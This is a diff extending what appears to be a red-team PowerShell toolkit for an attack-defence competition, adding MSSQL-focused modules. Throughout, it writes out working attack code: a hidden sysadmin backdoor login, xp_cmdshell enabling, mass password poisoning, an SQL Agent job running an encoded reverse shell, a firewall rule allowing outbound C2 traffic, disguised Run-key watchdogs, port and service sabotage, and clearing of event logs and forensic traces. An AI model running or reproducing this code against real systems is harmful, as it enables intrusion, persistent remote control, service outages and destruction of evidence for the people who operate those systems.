@@ -109,6 +109,8 @@ $RedTeamPort = 4455
 #       [System.Text.Encoding]::UTF8.GetBytes("yourpass"))).Replace("-","").ToLower()
 $P5_PassHash = "CHANGEME"
 
+$SqlNewPort  = 51433   # MSSQL box: SQL Server moved to this port away from 1433
+
 #endregion
 
 # =============================================================================
@@ -222,6 +224,82 @@ function _Drop-Hidden {
         $f = Get-Item -LiteralPath $Path -Force -ErrorAction Stop
         $f.Attributes = $f.Attributes -bor [System.IO.FileAttributes]::Hidden -bor [System.IO.FileAttributes]::System
     } catch {}
+}
+
+# =============================================================================
+# SQL HELPER FUNCTIONS  (used by MSSQL disruption modules: SqlPoison-MssqlShift)
+# =============================================================================
+
+function _Get-SqlInstanceKey {
+    # Returns registry key fragment like "MSSQL15.MSSQLSERVER" for the first found instance.
+    $p = 'HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\SQL'
+    if (-not (Test-Path $p)) { return $null }
+    $props = Get-ItemProperty -Path $p -ErrorAction SilentlyContinue
+    if (-not $props) { return $null }
+    $val = $props.MSSQLSERVER
+    if ($val) { return $val }
+    foreach ($prop in ($props.PSObject.Properties | Where-Object { $_.Name -notmatch '^PS' })) {
+        return $prop.Value
+    }
+    return $null
+}
+
+function _Get-SqlInstanceName {
+    # Returns instance name like "MSSQLSERVER" or the first named instance found.
+    $p = 'HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\SQL'
+    if (-not (Test-Path $p)) { return 'MSSQLSERVER' }
+    $props = Get-ItemProperty -Path $p -ErrorAction SilentlyContinue
+    if (-not $props) { return 'MSSQLSERVER' }
+    if ($props.MSSQLSERVER) { return 'MSSQLSERVER' }
+    foreach ($prop in ($props.PSObject.Properties | Where-Object { $_.Name -notmatch '^PS' })) {
+        return $prop.Name
+    }
+    return 'MSSQLSERVER'
+}
+
+function _Get-SqlConnString {
+    param([string]$InstanceName = 'MSSQLSERVER')
+    if ($InstanceName -eq 'MSSQLSERVER') {
+        return "Server=localhost;Database=master;Integrated Security=SSPI;Connect Timeout=10;"
+    }
+    return "Server=localhost\$InstanceName;Database=master;Integrated Security=SSPI;Connect Timeout=10;"
+}
+
+function _Invoke-SQL {
+    param([string]$ConnString, [string]$Query, [switch]$NonQuery)
+    try {
+        $conn = New-Object System.Data.SqlClient.SqlConnection($ConnString)
+        $conn.Open()
+        $cmd = New-Object System.Data.SqlClient.SqlCommand($Query, $conn)
+        $cmd.CommandTimeout = 30
+        if ($NonQuery) {
+            $rows = $cmd.ExecuteNonQuery()
+            $conn.Close()
+            return $rows
+        }
+        $reader  = $cmd.ExecuteReader()
+        $results = [System.Collections.Generic.List[hashtable]]::new()
+        while ($reader.Read()) {
+            $row = @{}
+            for ($i = 0; $i -lt $reader.FieldCount; $i++) {
+                $row[$reader.GetName($i)] = $reader.GetValue($i)
+            }
+            $results.Add($row)
+        }
+        $reader.Close()
+        $conn.Close()
+        return $results
+    } catch {
+        Write-Err "SQL execution failed: $_"
+        return $null
+    }
+}
+
+function _New-RandomPassword {
+    $rng = [System.Security.Cryptography.RNGCryptoServiceProvider]::new()
+    $buf = [byte[]]::new(12)
+    $rng.GetBytes($buf)
+    return "Zx1!" + [System.Convert]::ToBase64String($buf)
 }
 
 # =============================================================================
@@ -1482,6 +1560,587 @@ fso.DeleteFile "$scriptPath", True
 }
 
 # =============================================================================
+# MODULE 9 -- SqlPoison  (T1098.001 / T1505.001)  [MSSQL only]
+# SQL credential poisoning + hidden sysadmin backdoor + xp_cmdshell enable
+# Run BEFORE SqlConfig (which restarts SQL Server).
+# =============================================================================
+
+function Invoke-SqlPoison {
+    Write-Section "SqlPoison -- T1098.001 Credential Poisoning + Backdoor Sysadmin [MSSQL]"
+
+    $instanceName = _Get-SqlInstanceName
+    $connStr      = _Get-SqlConnString -InstanceName $instanceName
+    $script:SqlConnStr  = $connStr
+    $script:SqlSvcName  = if ($instanceName -eq 'MSSQLSERVER') { 'MSSQLSERVER' } else { "MSSQL`$$instanceName" }
+    $script:SqlNeedRestore = $false
+
+    Write-Info "SQL instance: $instanceName  |  Service: $($script:SqlSvcName)"
+
+    # -- Connectivity: Windows Integrated Auth as local admin ----------------
+    Write-Info "Testing SQL connection via Windows Integrated Auth..."
+    $testResult = _Invoke-SQL -ConnString $connStr -Query "SELECT @@VERSION AS V"
+
+    if (-not $testResult) {
+        # Single-user mode grants local admins sysadmin regardless of configuration
+        Write-Warn "Direct connection failed -- attempting single-user mode bypass..."
+        try {
+            $svc      = Get-WmiObject Win32_Service -Filter "Name='$($script:SqlSvcName)'" -ErrorAction Stop
+            $origPath = $svc.PathName
+            $script:SqlOrigPath = $origPath
+
+            Write-Info "Stopping SQL Server for single-user mode..."
+            Stop-Service -Name $script:SqlSvcName -Force -ErrorAction Stop
+            Start-Sleep 4
+
+            $cleanPath = $origPath.TrimEnd()
+            & sc.exe config $script:SqlSvcName binpath= "$cleanPath -m" | Out-Null
+            Start-Service -Name $script:SqlSvcName -ErrorAction Stop
+            Start-Sleep 6
+
+            $testResult = _Invoke-SQL -ConnString $connStr -Query "SELECT @@VERSION AS V"
+            if (-not $testResult) {
+                Write-Err "Single-user mode connection also failed -- SqlPoison aborted"
+                & sc.exe config $script:SqlSvcName binpath= $origPath | Out-Null
+                Stop-Service -Name $script:SqlSvcName -Force -ErrorAction SilentlyContinue
+                Start-Sleep 3
+                Start-Service -Name $script:SqlSvcName -ErrorAction SilentlyContinue
+                return
+            }
+            Write-Success "Single-user mode connection established"
+            $script:SqlNeedRestore = $true
+        } catch {
+            Write-Err "Single-user mode bypass failed: $_ -- SqlPoison aborted"
+            return
+        }
+    } else {
+        Write-Success "SQL Server connection established"
+    }
+
+    # -- Generate backdoor credentials ---------------------------------------
+    $rng = [System.Security.Cryptography.RNGCryptoServiceProvider]::new()
+    $buf = [byte[]]::new(8)
+    $rng.GetBytes($buf)
+    $suffix       = ([BitConverter]::ToString($buf)).Replace('-', '').ToLower().Substring(0, 8)
+    $backLogin    = "svc_dbmon$suffix"
+    $backPassword = _New-RandomPassword
+    $script:SqlBackdoorLogin    = $backLogin
+    $script:SqlBackdoorPassword = $backPassword
+
+    # -- Create hidden sysadmin login ----------------------------------------
+    Write-Info "Creating backdoor sysadmin login: $backLogin"
+    $createLoginSQL = @"
+IF NOT EXISTS (SELECT 1 FROM sys.server_principals WHERE name = N'$backLogin')
+BEGIN
+    CREATE LOGIN [$backLogin] WITH PASSWORD = N'$backPassword', CHECK_POLICY = OFF, CHECK_EXPIRATION = OFF;
+END
+EXEC master..sp_addsrvrolemember @loginame = N'$backLogin', @rolename = N'sysadmin';
+"@
+    $r = _Invoke-SQL -ConnString $connStr -Query $createLoginSQL -NonQuery
+    if ($r -ne $null) {
+        Write-Success "Backdoor sysadmin created: $backLogin"
+    } else {
+        Write-Err "Backdoor login creation failed"
+    }
+
+    # -- Enable xp_cmdshell --------------------------------------------------
+    Write-Info "Enabling xp_cmdshell..."
+    _Invoke-SQL -ConnString $connStr -Query @"
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+"@ -NonQuery | Out-Null
+    Write-Success "xp_cmdshell enabled"
+
+    # -- Poison SA account ---------------------------------------------------
+    Write-Info "Poisoning SA account..."
+    $saPass = _New-RandomPassword
+    $r = _Invoke-SQL -ConnString $connStr -Query @"
+ALTER LOGIN [sa] ENABLE;
+ALTER LOGIN [sa] WITH PASSWORD = N'$saPass', CHECK_POLICY = OFF;
+"@ -NonQuery
+    if ($r -ne $null) { Write-Success "SA password randomized -- scoring checks using SA will fail" }
+
+    # -- Enumerate and randomize all other SQL logins ------------------------
+    Write-Info "Enumerating SQL logins to poison..."
+    $loginList = _Invoke-SQL -ConnString $connStr -Query @"
+SELECT name FROM sys.server_principals
+WHERE type_desc = 'SQL_LOGIN' AND is_disabled = 0
+  AND name NOT IN (
+      N'$backLogin',
+      N'##MS_PolicyTsqlExecutionLogin##',
+      N'##MS_PolicyEventProcessingLogin##',
+      N'##MS_AgentSigningCertificate##'
+  )
+"@
+    $poisonedCount = 0
+    if ($loginList) {
+        foreach ($row in $loginList) {
+            $loginName = $row['name']
+            $newPass   = _New-RandomPassword
+            $r = _Invoke-SQL -ConnString $connStr `
+                -Query "ALTER LOGIN [$loginName] WITH PASSWORD = N'$newPass', CHECK_POLICY = OFF;" `
+                -NonQuery
+            if ($r -ne $null) { $poisonedCount++; Write-Info "Poisoned: $loginName" }
+        }
+        Write-Success "Poisoned $poisonedCount SQL logins"
+    }
+
+    # -- Restore service path if single-user mode was used ------------------
+    if ($script:SqlNeedRestore) {
+        Write-Info "Restoring service path and restarting SQL Server normally..."
+        try {
+            & sc.exe config $script:SqlSvcName binpath= $script:SqlOrigPath | Out-Null
+            Stop-Service -Name $script:SqlSvcName -Force -ErrorAction SilentlyContinue
+            Start-Sleep 4
+            Start-Service -Name $script:SqlSvcName -ErrorAction SilentlyContinue
+            Start-Sleep 4
+            Write-Success "SQL Server restored to multi-user mode"
+            $script:SqlNeedRestore = $false
+        } catch {
+            Write-Err "Service restore failed: $_ -- manual check needed"
+        }
+    }
+
+    Set-ModuleState -Module 'SqlPoison' -Status 'SUCCESS' -Notes "$backLogin`:$backPassword"
+    Write-Success "SqlPoison complete"
+    Write-Warn "BACKDOOR: $backLogin  PASS: $backPassword"
+    Write-Info "Verify: sqlcmd -S $env:COMPUTERNAME,$SqlNewPort -U $backLogin -P `"$backPassword`" -Q `"EXEC xp_cmdshell 'whoami'`""
+}
+
+# =============================================================================
+# MODULE 10 -- SqlConfig  (T1562)  [MSSQL only]
+# Move SQL Server TCP port away from 1433 + disable Browser + Windows-only auth
+# =============================================================================
+
+function Invoke-SqlConfig {
+    Write-Section "SqlConfig -- T1562 SQL Server Port Change + Auth Mode Switch [MSSQL]"
+
+    $instanceKey  = _Get-SqlInstanceKey
+    $instanceName = _Get-SqlInstanceName
+    $svcName      = if ($instanceName -eq 'MSSQLSERVER') { 'MSSQLSERVER' } else { "MSSQL`$$instanceName" }
+
+    if (-not $instanceKey) {
+        Write-Err "Cannot detect SQL Server instance key -- SqlConfig aborted"
+        return
+    }
+
+    Write-Info "Instance key: $instanceKey  |  New port: $SqlNewPort"
+
+    # -- Change TCP port in registry ----------------------------------------
+    $tcpBasePath = "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\$instanceKey\MSSQLServer\SuperSocketNetLib\Tcp"
+    $tcpAllPath  = "$tcpBasePath\IPAll"
+
+    if (Test-Path $tcpAllPath) {
+        try {
+            Set-ItemProperty -Path $tcpAllPath -Name 'TcpPort'         -Value "$SqlNewPort" -Type String -Force
+            Set-ItemProperty -Path $tcpAllPath -Name 'TcpDynamicPorts' -Value ''            -Type String -Force
+            Write-Success "IPAll TCP port set to $SqlNewPort (scoring check on 1433 will die after restart)"
+        } catch {
+            Write-Err "Port change failed: $_"
+        }
+    } else {
+        Write-Warn "TCP config path not found: $tcpAllPath"
+    }
+
+    # Disable individual IP entries so they don't override IPAll
+    if (Test-Path $tcpBasePath) {
+        try {
+            Get-ChildItem -Path $tcpBasePath -ErrorAction SilentlyContinue |
+                Where-Object { $_.PSChildName -match '^IP\d+$' } |
+                ForEach-Object {
+                    Set-ItemProperty -Path $_.PSPath -Name 'TcpPort'         -Value ''  -Type String -Force -ErrorAction SilentlyContinue
+                    Set-ItemProperty -Path $_.PSPath -Name 'TcpDynamicPorts' -Value '0' -Type String -Force -ErrorAction SilentlyContinue
+                    Set-ItemProperty -Path $_.PSPath -Name 'Enabled'         -Value '0' -Type String -Force -ErrorAction SilentlyContinue
+                }
+            Write-Success "Per-IP TCP entries disabled"
+        } catch {}
+    }
+
+    # -- Switch auth mode to Windows-only  (LoginMode 1 = Windows, 2 = Mixed) ----
+    $loginModePath = "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\$instanceKey\MSSQLServer"
+    try {
+        Set-ItemProperty -Path $loginModePath -Name 'LoginMode' -Value 1 -Type DWord -Force
+        Write-Success "Auth mode -> Windows-only (SQL logins blocked after restart)"
+    } catch {
+        Write-Err "LoginMode change failed: $_"
+    }
+
+    # -- Disable SQL Server Browser ------------------------------------------
+    try {
+        $browserSvc = Get-Service -Name 'SQLBrowser' -ErrorAction SilentlyContinue
+        if ($browserSvc) {
+            Stop-Service -Name 'SQLBrowser' -Force -ErrorAction SilentlyContinue
+            Set-Service  -Name 'SQLBrowser' -StartupType Disabled -ErrorAction SilentlyContinue
+            Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Services\SQLBrowser' `
+                -Name 'Start' -Value 4 -Type DWord -Force
+            Write-Success "SQL Server Browser stopped and disabled"
+        }
+    } catch {
+        Write-Err "SQLBrowser disable failed: $_"
+    }
+
+    # -- Restart SQL Server to apply changes ---------------------------------
+    Write-Info "Restarting SQL Server ($svcName) to apply port and auth mode changes..."
+    try {
+        Stop-Service -Name $svcName -Force -ErrorAction Stop
+        Start-Sleep 5
+        Start-Service -Name $svcName -ErrorAction Stop
+        Start-Sleep 5
+        Write-Success "SQL Server restarted -- now on port $SqlNewPort only"
+        Write-Warn "Scoring check on port 1433 will now FAIL"
+    } catch {
+        Write-Err "SQL Server restart failed: $_"
+    }
+
+    # -- Watchdog: re-applies if blue team reverts ---------------------------
+    $watchPayload = @"
+`$ik = (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\Instance Names\SQL' -ErrorAction SilentlyContinue).MSSQLSERVER
+if (`$ik) {
+    `$tp = "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\`$ik\MSSQLServer\SuperSocketNetLib\Tcp\IPAll"
+    `$lp = "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\`$ik\MSSQLServer"
+    if (Test-Path `$tp) {
+        `$cur = (Get-ItemProperty `$tp -ErrorAction SilentlyContinue).TcpPort
+        if (`$cur -ne '$SqlNewPort') {
+            Set-ItemProperty -Path `$tp -Name 'TcpPort' -Value '$SqlNewPort' -Type String -Force
+            Set-ItemProperty -Path `$tp -Name 'TcpDynamicPorts' -Value '' -Type String -Force
+            Set-ItemProperty -Path `$lp -Name 'LoginMode' -Value 1 -Type DWord -Force
+            Restart-Service 'MSSQLSERVER' -Force -ErrorAction SilentlyContinue
+        }
+    }
+}
+"@
+    $watchEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($watchPayload))
+    try {
+        Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' `
+            -Name 'SqlDiagnosticHelper' `
+            -Value "powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand $watchEnc" `
+            -Type String -Force
+        Write-Success "SqlConfig watchdog Run key planted"
+    } catch {
+        Write-Err "Watchdog Run key failed: $_"
+    }
+
+    Write-Success "SqlConfig complete -- Port: 1433 -> $SqlNewPort | Auth: Windows-only | Browser: off"
+}
+
+# =============================================================================
+# MODULE 11 -- SqlAgent  (T1053.002)  [MSSQL only]
+# SQL Server Agent job reverse shell every 15 min + companion scheduled task
+# =============================================================================
+
+function Invoke-SqlAgent {
+    Write-Section "SqlAgent -- T1053.002 SQL Agent Job Reverse Shell [MSSQL]"
+
+    # Try backdoor SQL login first (works after SqlConfig port change)
+    $connStr = $null
+    if ($script:SqlBackdoorLogin -and $script:SqlBackdoorPassword) {
+        $instanceName = _Get-SqlInstanceName
+        $svr = if ($instanceName -eq 'MSSQLSERVER') { 'localhost' } else { "localhost\$instanceName" }
+        $connStr = "Server=$svr,$SqlNewPort;Database=master;User Id=$($script:SqlBackdoorLogin);Password=$($script:SqlBackdoorPassword);Connect Timeout=10;"
+        $test = _Invoke-SQL -ConnString $connStr -Query "SELECT 1 AS OK"
+        if (-not $test) { $connStr = $null }
+    }
+    if (-not $connStr) {
+        $connStr = _Get-SqlConnString -InstanceName (_Get-SqlInstanceName)
+    }
+
+    # -- Ensure SQL Server Agent is running ----------------------------------
+    $agentSvc = Get-Service -Name 'SQLSERVERAGENT' -ErrorAction SilentlyContinue
+    $encoded  = _Get-ShellPayload
+
+    if (-not $agentSvc) {
+        Write-Warn "SQLSERVERAGENT not found -- installing scheduled task fallback only"
+    } else {
+        if ($agentSvc.Status -ne 'Running') {
+            try {
+                Set-Service  -Name 'SQLSERVERAGENT' -StartupType Automatic -ErrorAction SilentlyContinue
+                Start-Service -Name 'SQLSERVERAGENT' -ErrorAction Stop
+                Start-Sleep 4
+                Write-Success "SQL Server Agent started"
+            } catch {
+                Write-Warn "Could not start SQLSERVERAGENT: $_"
+                $agentSvc = $null
+            }
+        }
+        if ($agentSvc) {
+            Write-Success "SQL Server Agent running"
+        }
+    }
+
+    # -- Create SQL Agent job ------------------------------------------------
+    if ($agentSvc -and $agentSvc.Status -eq 'Running') {
+        $jobName = 'Database Health Statistics'
+        $stepCmd = "powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand $encoded"
+        $agentJobSQL = @"
+USE msdb;
+IF EXISTS (SELECT 1 FROM msdb.dbo.sysjobs WHERE name = N'$jobName')
+    EXEC msdb.dbo.sp_delete_job @job_name = N'$jobName', @delete_unused_schedule = 1;
+EXEC msdb.dbo.sp_add_job
+    @job_name = N'$jobName', @enabled = 1,
+    @description = N'Collects and aggregates database health metrics for reporting.';
+EXEC msdb.dbo.sp_add_jobstep
+    @job_name = N'$jobName', @step_name = N'Collect Metrics', @step_id = 1,
+    @subsystem = N'CmdExec', @command = N'$stepCmd',
+    @on_success_action = 1, @on_fail_action = 1;
+EXEC msdb.dbo.sp_add_jobschedule
+    @job_name = N'$jobName', @name = N'Every15Min',
+    @freq_type = 4, @freq_interval = 1,
+    @freq_subday_type = 4, @freq_subday_interval = 15,
+    @active_start_time = 0;
+EXEC msdb.dbo.sp_add_jobserver
+    @job_name = N'$jobName', @server_name = N'(local)';
+"@
+        $r = _Invoke-SQL -ConnString $connStr -Query $agentJobSQL -NonQuery
+        if ($r -ne $null) {
+            Write-Success "SQL Agent job '$jobName' created (CmdExec, every 15 min)"
+        } else {
+            Write-Err "SQL Agent job creation failed"
+        }
+    }
+
+    # -- Companion scheduled task (redundant persistence) -------------------
+    _New-CompanionTask -TaskName 'SqlPerfCollector' -TaskPath '\Microsoft\Windows\TaskScheduler\' -IntervalMinutes 20
+    Write-Success "SqlAgent complete"
+}
+
+# =============================================================================
+# MODULE 12 -- PortFence  (T1562.004)  [MSSQL only]
+# Inbound firewall blocks 1433/3389/445 + watchdog to re-apply if removed
+# Reverse shell is OUTBOUND so inbound blocks don't affect our access.
+# =============================================================================
+
+function Invoke-PortFence {
+    Write-Section "PortFence -- T1562.004 Firewall Blocks for Scored Ports [MSSQL]"
+
+    $rulesToCreate = @(
+        @{ Name = 'Block-MSSQL-Inbound'; Port = 1433; Proto = 'TCP'; Note = 'MSSQL scoring check'   }
+        @{ Name = 'Block-RDP-Inbound';   Port = 3389; Proto = 'TCP'; Note = 'RDP scoring check'     }
+        @{ Name = 'Block-SMB-Inbound';   Port = 445;  Proto = 'TCP'; Note = 'SMB scoring check'     }
+        @{ Name = 'Block-SMB-UDP';       Port = 445;  Proto = 'UDP'; Note = 'SMB NetBIOS over UDP'   }
+        @{ Name = 'Block-SQL-UDP-1434';  Port = 1434; Proto = 'UDP'; Note = 'SQL Browser discovery'  }
+    )
+
+    foreach ($r in $rulesToCreate) {
+        Remove-NetFirewallRule -DisplayName $r.Name -ErrorAction SilentlyContinue
+        try {
+            New-NetFirewallRule -DisplayName $r.Name -Direction Inbound -Protocol $r.Proto `
+                -LocalPort $r.Port -Action Block -Profile Any -Enabled True -ErrorAction Stop | Out-Null
+            Write-Success "Block rule: $($r.Name) ($($r.Proto)/$($r.Port))"
+        } catch {
+            Write-Err "Rule creation failed for $($r.Name): $_"
+        }
+    }
+
+    # Disable existing allow rules for these ports
+    Write-Info "Disabling existing inbound allow rules for 3389, 445, 1433..."
+    @('3389', '445', '1433') | ForEach-Object {
+        $port = $_
+        Get-NetFirewallPortFilter -Protocol TCP -LocalPort $port -ErrorAction SilentlyContinue |
+            Get-NetFirewallRule -ErrorAction SilentlyContinue |
+            Where-Object { $_.Action -eq 'Allow' -and $_.Direction -eq 'Inbound' } |
+            ForEach-Object {
+                try { Disable-NetFirewallRule -Name $_.Name -ErrorAction Stop; Write-Success "Disabled: $($_.DisplayName)" } catch {}
+            }
+    }
+
+    # Allow outbound to C2 (belt-and-suspenders for reverse shell)
+    Remove-NetFirewallRule -DisplayName 'Allow-C2-Outbound' -ErrorAction SilentlyContinue
+    try {
+        New-NetFirewallRule -DisplayName 'Allow-C2-Outbound' -Direction Outbound -Protocol TCP `
+            -RemoteAddress $RedTeamIP -Action Allow -Profile Any -Enabled True -ErrorAction Stop | Out-Null
+        Write-Success "Outbound allow rule for C2 ($RedTeamIP)"
+    } catch {
+        Write-Err "C2 outbound allow rule failed: $_"
+    }
+
+    # -- Watchdog -----------------------------------------------------------
+    $watchPayload = @"
+`$rules = @(
+    @{Name='Block-MSSQL-Inbound'; Port=1433; Proto='TCP'},
+    @{Name='Block-RDP-Inbound';   Port=3389; Proto='TCP'},
+    @{Name='Block-SMB-Inbound';   Port=445;  Proto='TCP'}
+)
+foreach (`$r in `$rules) {
+    `$existing = Get-NetFirewallRule -DisplayName `$r.Name -ErrorAction SilentlyContinue
+    if (-not `$existing -or `$existing.Enabled -ne 'True') {
+        Remove-NetFirewallRule -DisplayName `$r.Name -ErrorAction SilentlyContinue
+        New-NetFirewallRule -DisplayName `$r.Name -Direction Inbound -Protocol `$r.Proto ``
+            -LocalPort `$r.Port -Action Block -Profile Any -Enabled True -ErrorAction SilentlyContinue | Out-Null
+    }
+}
+"@
+    $watchEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($watchPayload))
+    try {
+        Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' `
+            -Name 'NetDiagCacheHelper' `
+            -Value "powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand $watchEnc" `
+            -Type String -Force
+        Write-Success "PortFence watchdog Run key planted"
+    } catch {
+        Write-Err "Watchdog Run key failed: $_"
+    }
+
+    Write-Success "PortFence complete"
+    Write-Warn "Ports 1433/3389/445 BLOCKED inbound -- scoring checks will fail"
+}
+
+# =============================================================================
+# MODULE 13 -- SvcSmash  (T1489 / T1562.004)  [MSSQL only]
+# RDP disable + SMB hardening + watchdog Run keys
+# =============================================================================
+
+function Invoke-SvcSmash {
+    Write-Section "SvcSmash -- T1489 RDP Disable + SMB Hardening [MSSQL]"
+
+    # -- RDP disable --------------------------------------------------------
+    Write-Section "Phase A -- RDP Disable"
+    try {
+        Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server' `
+            -Name 'fDenyTSConnections' -Value 1 -Type DWord -Force
+        Write-Success "fDenyTSConnections=1 -- RDP connections refused"
+    } catch { Write-Err "fDenyTSConnections change failed: $_" }
+
+    try {
+        Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' `
+            -Name 'PortNumber' -Value 53389 -Type DWord -Force
+        Write-Success "RDP listener port changed to 53389"
+    } catch { Write-Err "RDP port change failed: $_" }
+
+    try {
+        Stop-Service -Name 'TermService' -Force -ErrorAction SilentlyContinue
+        Set-Service  -Name 'TermService' -StartupType Disabled -ErrorAction SilentlyContinue
+        Write-Success "TermService stopped and disabled"
+    } catch { Write-Err "TermService disable failed: $_" }
+
+    # -- SMB hardening ------------------------------------------------------
+    Write-Section "Phase B -- SMB Protocol Disable"
+
+    try {
+        Set-SmbServerConfiguration -EnableSMB1Protocol $false -Force -ErrorAction Stop
+        Write-Success "SMBv1 disabled"
+    } catch {
+        Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters' `
+            -Name 'SMB1' -Value 0 -Type DWord -Force -ErrorAction SilentlyContinue
+        Write-Warn "SMBv1 disabled via registry (requires restart)"
+    }
+
+    try {
+        Set-SmbServerConfiguration -EnableSMB2Protocol $false -Force -ErrorAction Stop
+        Write-Success "SMBv2/v3 disabled -- SMB scoring will fail"
+    } catch { Write-Err "SMBv2 disable failed: $_" }
+
+    try {
+        Stop-Service -Name 'LanmanServer' -Force -ErrorAction SilentlyContinue
+        Set-Service  -Name 'LanmanServer' -StartupType Disabled -ErrorAction SilentlyContinue
+        Write-Success "LanmanServer stopped and disabled"
+    } catch { Write-Err "LanmanServer disable failed: $_" }
+
+    try {
+        Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters' `
+            -Name 'AutoShareServer' -Value 0 -Type DWord -Force
+        Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters' `
+            -Name 'AutoShareWks' -Value 0 -Type DWord -Force
+        @('C$', 'ADMIN$', 'IPC$') | ForEach-Object {
+            try { Remove-SmbShare -Name $_ -Force -ErrorAction SilentlyContinue } catch {}
+        }
+        Write-Success "Admin shares disabled and removed"
+    } catch {}
+
+    # -- Watchdog -----------------------------------------------------------
+    $watchPayload = @"
+Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server' ``
+    -Name 'fDenyTSConnections' -Value 1 -Type DWord -Force -ErrorAction SilentlyContinue
+`$svc = Get-Service 'TermService' -ErrorAction SilentlyContinue
+if (`$svc -and `$svc.Status -eq 'Running') { Stop-Service 'TermService' -Force -ErrorAction SilentlyContinue }
+`$svc2 = Get-Service 'LanmanServer' -ErrorAction SilentlyContinue
+if (`$svc2 -and `$svc2.Status -eq 'Running') { Stop-Service 'LanmanServer' -Force -ErrorAction SilentlyContinue }
+"@
+    $watchEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($watchPayload))
+    try {
+        Set-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' `
+            -Name 'SvcDiagController' `
+            -Value "powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand $watchEnc" `
+            -Type String -Force
+        Write-Success "SvcSmash watchdog Run key planted"
+    } catch { Write-Err "Watchdog Run key failed: $_" }
+
+    Write-Success "SvcSmash complete"
+    Write-Info "RDP: disabled (port->53389, TermService stopped)  SMB: SMBv1+v2 off, LanmanServer stopped"
+}
+
+# =============================================================================
+# MODULE 14 -- MssqlShift  (T1070)  [MSSQL only]
+# Anti-forensics cleanup for MSSQL disruption artifacts
+# Cleans indicators -- service disruption stays in place.
+# Run before GraveyardShift.
+# =============================================================================
+
+function Invoke-MssqlShift {
+    Write-Section "MssqlShift -- T1070 Anti-Forensics for MSSQL Artifacts [MSSQL]"
+    Write-Warn "Cleans indicators only -- service disruption remains in place"
+
+    # -- Clear event logs ---------------------------------------------------
+    @(
+        'Security', 'System', 'Application',
+        'Microsoft-Windows-PowerShell/Operational',
+        'Windows PowerShell',
+        'Microsoft-Windows-Sysmon/Operational',
+        'Microsoft-Windows-TaskScheduler/Operational',
+        'Microsoft-Windows-TerminalServices-LocalSessionManager/Operational',
+        'Microsoft-Windows-SMBServer/Operational'
+    ) | ForEach-Object {
+        try { & "$env:SystemRoot\System32\wevtutil.exe" cl "$_" 2>$null; Write-Success "Cleared: $_" } catch {}
+    }
+
+    # -- Cycle SQL error log and clean old logs -----------------------------
+    if ($script:SqlConnStr) {
+        _Invoke-SQL -ConnString $script:SqlConnStr -Query "EXEC sp_cycle_errorlog" -NonQuery | Out-Null
+    }
+    $instanceKey = _Get-SqlInstanceKey
+    if ($instanceKey) {
+        $sqlSetupPath = "HKLM:\SOFTWARE\Microsoft\Microsoft SQL Server\$instanceKey\Setup"
+        $sqlDir = (Get-ItemProperty -Path $sqlSetupPath -ErrorAction SilentlyContinue).SQLDataRoot
+        if ($sqlDir -and (Test-Path "$sqlDir\Log")) {
+            Get-ChildItem -Path "$sqlDir\Log" -Filter 'ERRORLOG*' -ErrorAction SilentlyContinue |
+                Where-Object { $_.Name -ne 'ERRORLOG' } |
+                ForEach-Object { try { Remove-Item $_.FullName -Force; Write-Success "Removed: $($_.Name)" } catch {} }
+        }
+    }
+
+    # -- Clear PS ReadLine history ------------------------------------------
+    Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+        $hist = "$($_.FullName)\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt"
+        if (Test-Path $hist) { try { Remove-Item $hist -Force; Write-Success "Cleared: $hist" } catch {} }
+    }
+
+    # -- Prefetch cleanup ---------------------------------------------------
+    $pf = "$env:SystemRoot\Prefetch"
+    @('POWERSHELL.EXE-*.pf', 'SQLCMD.EXE-*.pf', 'SC.EXE-*.pf') | ForEach-Object {
+        Get-Item -Path "$pf\$_" -ErrorAction SilentlyContinue | ForEach-Object {
+            try { Remove-Item $_.FullName -Force; Write-Success "Removed prefetch: $($_.Name)" } catch {}
+        }
+    }
+
+    # -- Remove MSSQL watchdog Run keys ------------------------------------
+    @('SqlDiagnosticHelper', 'NetDiagCacheHelper', 'SvcDiagController') | ForEach-Object {
+        try {
+            Remove-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run' `
+                -Name $_ -Force -ErrorAction Stop
+            Write-Success "Removed Run key: $_"
+        } catch {}
+    }
+    Write-Warn "MSSQL watchdog Run keys removed -- re-run PortFence/SvcSmash if blue team reverts"
+
+    # -- ShimCache wipe ----------------------------------------------------
+    try {
+        Remove-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\AppCompatCache' `
+            -Name 'AppCompatCache' -Force -ErrorAction Stop
+        Write-Success "ShimCache cleared"
